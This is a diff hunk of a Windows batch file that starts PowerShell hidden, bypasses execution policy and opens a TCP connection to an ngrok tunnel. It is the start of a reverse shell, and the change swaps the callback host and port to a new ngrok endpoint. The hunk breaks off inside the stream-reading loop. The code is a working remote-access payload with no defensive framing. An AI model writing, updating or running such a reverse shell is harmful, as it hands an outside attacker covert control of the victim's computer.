@@ -1,6 +1,6 @@
 @echo off
 powershell -NoP -NonI -W Hidden -Exec Bypass ^
-"$client = New-Object System.Net.Sockets.TCPClient('2.tcp.ngrok.io',11630); ^
+"$client = New-Object System.Net.Sockets.TCPClient('0.tcp.sa.ngrok.io',12478); ^
 $stream = $client.GetStream(); ^
 [byte[]]$bytes = 0..65535|%{0}; ^
 while(($i = $stream.Read($bytes,0,$bytes.Length)) -ne 0){ ^
